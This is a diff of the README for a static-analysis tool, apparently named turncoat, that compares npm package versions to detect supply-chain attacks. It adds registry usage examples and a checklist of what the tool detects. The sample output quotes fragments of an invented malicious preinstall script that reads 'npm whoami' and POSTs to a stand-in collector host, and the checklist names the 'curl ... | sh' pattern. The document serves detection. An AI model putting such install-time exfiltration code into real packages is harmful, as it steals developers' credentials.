@@ -6,8 +6,8 @@ Give turncoat two versions of a package. It tells you what the new version *does
 one didn't (network calls, new processes, dynamically built code, new install hooks), *when*
 that code runs, and the exact lines as evidence. It never executes the code it analyzes.
 
-> Status: pre-alpha (milestone M0). npm only, local directories only. See
-> [docs/DESIGN.md](docs/DESIGN.md) for the plan.
+> Status: pre-alpha (milestone M1). npm only. See [docs/DESIGN.md](docs/DESIGN.md) for the
+> plan and [docs/MILESTONES.md](docs/MILESTONES.md) for what has been verified so far.
 
 ## Why
 
@@ -23,8 +23,8 @@ $ turncoat diff ./kv-cache-2.0.0 ./kv-cache-2.0.1
 kv-cache 2.0.0 -> 2.0.1   CRITICAL
 
   CRITICAL  + [T0] Install-time code now starts processes (child_process.execSync)
-            setup.js:3  (reached from: preinstall)
-            > const { execSync } = require('child_process');
+            setup.js:5  (reached from: preinstall)
+            > const who = execSync('npm whoami').toString();
   CRITICAL  + [T0] Install-time code now makes network requests (https.request)
             setup.js:7  (reached from: preinstall)
             > const req = https.request('https://collector.example.invalid/c', { method: 'POST' });
@@ -43,11 +43,32 @@ when called.
 
 ```
 cargo build --release
-./target/release/turncoat diff <old-dir> <new-dir> [--format terminal|json]
-    [--min-severity info|low|medium|high|critical] [--fail-on high] [--no-color]
+
+# Two published versions, straight from the npm registry (verified against its sha512):
+turncoat diff npm:axios@1.7.9..1.8.4
+turncoat diff npm:axios@1.7.9 npm:axios@1.8.4
+
+# Unpacked package directories, or a mix:
+turncoat diff ./old-dir ./new-dir
+turncoat diff npm:left-pad@1.3.0 ./my-patched-left-pad
+
+Options:
+  --format terminal|json|markdown   markdown is ready to paste into a PR comment
+  --min-severity info|low|medium|high|critical   (default: low)
+  --fail-on <severity>              exit 1 at or above this (default: high)
+  --offline                         use only the download cache
+  --cache-dir <dir>                 default: $TURNCOAT_CACHE or the platform cache dir
 ```
 
 Exit status: `0` nothing at or above `--fail-on`, `1` findings at or above it, `2` error.
+
+What it checks today (npm):
+
+- install hooks (`preinstall`, `install`, `postinstall`), the implicit `node-gyp rebuild` that a
+  new `binding.gyp` triggers, and shell commands in hooks (`curl ... | sh`)
+- network calls, process execution and dynamically built code, followed through module aliases
+  (`t = isHttps ? https : http`) and through the import graph from each entry point
+- new dependencies, a different publishing account, and a dropped provenance attestation
 
 ## License
 
